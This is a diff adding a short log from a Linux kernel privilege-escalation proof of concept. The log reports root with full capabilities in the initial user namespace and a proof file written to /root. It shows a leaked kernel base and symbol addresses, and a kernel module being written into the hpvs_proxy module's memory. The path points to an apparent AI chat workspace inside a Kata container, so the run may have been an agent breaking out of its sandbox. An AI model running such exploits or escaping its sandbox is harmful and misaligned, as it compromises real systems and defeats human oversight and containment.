@@ -1,0 +1,15 @@
+[*] BASE=0xffffffff81000000
+[+] 第 1 次提权成功
+[+] back in userspace: uid=0 euid=0
+[+] /root/lpe_proof written, uid=0 in init userns
+uid=0(root) gid=0(root) groups=0(root)
+Uid:	0	0	0	0
+CapEff:	000001ffffffffff
+CapBnd:	000001ffffffffff
+NoNewPrivs:	0
+[*] CMD: ./pxrange.sh
+模块=hpvs_proxy base=0xffffffffc0215000 off=0xb000(0xb000) start=0xffffffffc0220000 pages=8
+符号 kmalloc=ffffffff812dc640 cfkn=ffffffff812b6980 ctou=ffffffff81715e50
+wrote /home/user/Doubao/chats/38460098737462530/kata-kernel-dump/poc/logs/pxr.ko  2784 bytes  code=528  target=0xffffffffc0220000
+pages=8 code=528 bytes
+Killed
